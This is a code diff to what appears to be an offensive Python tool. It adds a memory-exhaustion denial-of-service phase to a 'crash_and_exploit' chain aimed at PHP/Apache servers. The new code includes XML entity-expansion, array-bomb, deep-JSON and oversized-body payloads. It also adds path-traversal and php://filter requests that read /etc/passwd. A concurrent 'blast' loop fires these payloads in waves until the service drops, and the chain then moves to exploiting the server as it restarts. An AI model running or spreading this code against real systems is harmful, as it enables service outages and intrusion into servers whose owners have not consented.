@@ -81,6 +81,22 @@ CRASH_PAYLOADS = [
     ("php://filter/convert.base64-encode/resource=" + "../" * 100 + "etc/passwd", "php_filter_deep"),
     ("data://text/plain;base64," + "A" * 10000, "data_wrapper_large"),
     ('O:' + '9' * 20 + ':"a":0:{}', "serialize_huge_class"),
+
+    # Memory exhaustion — make PHP allocate huge amounts of RAM
+    ("a]" * 25000, "regex_backtrack_bomb"),
+    ("str_repeat('A',999999999)", "php_str_repeat"),
+    # Array bomb — PHP creates massive arrays from query string
+    ("&".join(f"a[{i}]=" + "B" * 500 for i in range(500)), "array_bomb_500"),
+    # Serialized object with huge string
+    (f'a:1:{{s:1:"x";s:9999999:"{{}}"}}', "serialize_huge_string"),
+    # XML entity expansion (billion laughs lite)
+    ('<?xml version="1.0"?><!DOCTYPE a[<!ENTITY x "' + "AAAAAAAAAA" * 100 + '">]><b>' + '&x;' * 100 + '</b>', "xml_billion_laughs_lite"),
+    # Deep JSON nesting to exhaust stack
+    ('{"a":' * 200 + '"x"' + '}' * 200, "json_deep_nest_200"),
+    # POST body memory exhaust
+    ("x=" + "A" * 500000, "post_body_500k"),
+    # Multipart form with huge boundary
+    ("------" + "A" * 50000 + "\r\nContent-Disposition: form-data; name=\"f\"\r\n\r\ntest\r\n------" + "A" * 50000 + "--", "multipart_huge_boundary"),
 ]
 
 
@@ -280,6 +296,86 @@ async def probe_restart_vulns(target: str, port: int,
     return "; ".join(vulns_found) if vulns_found else ""
 
 
+async def memory_exhaust(target: str, port: int = 80,
+                           use_tls: bool = False,
+                           on_progress: Optional[Callable] = None) -> bool:
+    """Exhaust PHP memory across all Apache workers simultaneously.
+    Sends requests that force PHP to allocate maximum memory until
+    workers get killed by OOM or hit memory_limit and error out.
+    """
+    if on_progress:
+        on_progress("Memory exhaustion attack starting...")
+
+    # These payloads make PHP allocate lots of memory
+    memory_payloads = [
+        # Array bomb via query string — PHP parses all into $_GET
+        "/?" + "&".join(f"a[{i}][{j}]={'X'*200}" for i in range(50) for j in range(20)),
+        # POST with massive body
+        "/index.php",
+        # Deep include chain via LFI
+        "/page.php?p=" + "....//....//....//....//....//....//....//....//....//....//etc/passwd" * 5,
+        # PHP filter chain (causes base64 encoding of large files)
+        "/page.php?p=php://filter/convert.base64-encode/resource=....//....//....//....//etc/services",
+        # Repeated heavy requests to same endpoint
+        "/lookup.php?domain=" + "A" * 5000,
+        "/ping.php?host=" + "B" * 5000,
+        "/api.php?action=debug&data=" + "C" * 10000,
+    ]
+
+    # Fire all simultaneously across multiple batches
+    service_down = False
+    sem = asyncio.Semaphore(30)
+
+    async def blast(url, body=None):
+        nonlocal service_down
+        if service_down:
+            return
+        async with sem:
+            try:
+                if body:
+                    s, _, _ = await _http_request(target, port, url, method="POST",
+                                                   body=body, use_tls=use_tls, timeout=10,
+                                                   headers={"Content-Type": "application/x-www-form-urlencoded"})
+                else:
+                    s, _, _ = await _http_request(target, port, url,
+                                                   use_tls=use_tls, timeout=10)
+                if s in (0, 502, 503):
+                    service_down = True
+                    if on_progress:
+                        on_progress(f"Worker killed! Status: {s}")
+            except Exception:
+                pass
+
+    for wave in range(5):  # 5 waves
+        if service_down:
+            break
+        if on_progress:
+            on_progress(f"Wave {wave+1}/5 — blasting {len(memory_payloads)} memory payloads x10...")
+
+        tasks = []
+        for payload_url in memory_payloads:
+            # Send each payload 10 times simultaneously
+            for _ in range(10):
+                if payload_url == "/index.php":
+                    tasks.append(blast(payload_url, "x=" + "A" * 200000))
+                else:
+                    tasks.append(blast(payload_url))
+
+        await asyncio.gather(*tasks)
+
+        # Check if service is still up
+        s, _, _ = await _http_request(target, port, "/", use_tls=use_tls, timeout=3)
+        if s == 0 or s in (502, 503):
+            service_down = True
+            if on_progress:
+                on_progress("Service DOWN from memory exhaustion!")
+            break
+
+        await asyncio.sleep(0.5)
+
+    return service_down
+
+
 async def crash_and_exploit(target: str, port: int = 80,
                               use_tls: bool = False) -> dict:
     """Full crash fuzzing + restart exploitation chain."""
@@ -307,20 +403,36 @@ async def crash_and_exploit(target: str, port: int = 80,
 
     progress(f"Testing {len(CRASH_PAYLOADS)} crash payloads on {len(endpoints)} endpoints")
 
-    # Fuzz each endpoint
-    all_crashes = []
-    params = ["input", "data", "q", "id", "page", "file", "cmd", "host",
-              "domain", "name", "value", "search", "query"]
+    # Phase 1: Memory exhaustion (most effective against PHP)
+    progress("Phase 1: Memory exhaustion attack...")
+    mem_crashed = await memory_exhaust(target, port, use_tls, progress)
 
-    for ep in endpoints[:5]:  # Limit to top 5 endpoints
-        for param in params[:5]:  # Limit to top 5 params
-            crashes = await fuzz_endpoint(target, port, ep, param, use_tls, progress)
-            all_crashes.extend(crashes)
-            if any(c.crashed and c.crash_type in ("connection_reset", "502_bad_gateway") for c in crashes):
-                progress("Service crashed — moving to restart monitoring")
+    all_crashes = []
+    if mem_crashed:
+        crash = CrashResult(crashed=True, crash_type="memory_exhaustion",
+                           crash_endpoint="/", evidence="PHP workers killed by OOM")
+        # Wait for restart and exploit
+        restart = await wait_and_exploit(target, port, "/", use_tls, progress)
+        if restart:
+            crash.restart_detected = restart.restart_detected
+            crash.restart_time = restart.restart_time
+            crash.post_restart_vuln = restart.post_restart_vuln
+        all_crashes.append(crash)
+    else:
+        # Phase 2: Targeted crash fuzzing on individual endpoints
+        progress("Phase 2: Targeted crash fuzzing...")
+        params = ["input", "data", "q", "id", "page", "file", "cmd", "host",
+                  "domain", "name", "value", "search", "query"]
+
+        for ep in endpoints[:5]:
+            for param in params[:5]:
+                crashes = await fuzz_endpoint(target, port, ep, param, use_tls, progress)
+                all_crashes.extend(crashes)
+                if any(c.crashed and c.crash_type in ("connection_reset", "502_bad_gateway") for c in crashes):
+                    progress("Service crashed — moving to restart monitoring")
+                    break
+            if all_crashes and all_crashes[-1].crashed:
                 break
-        if all_crashes and all_crashes[-1].crashed:
-            break
 
     result["crashes_found"] = len(all_crashes)
     result["findings"] = [c.to_dict() for c in all_crashes]
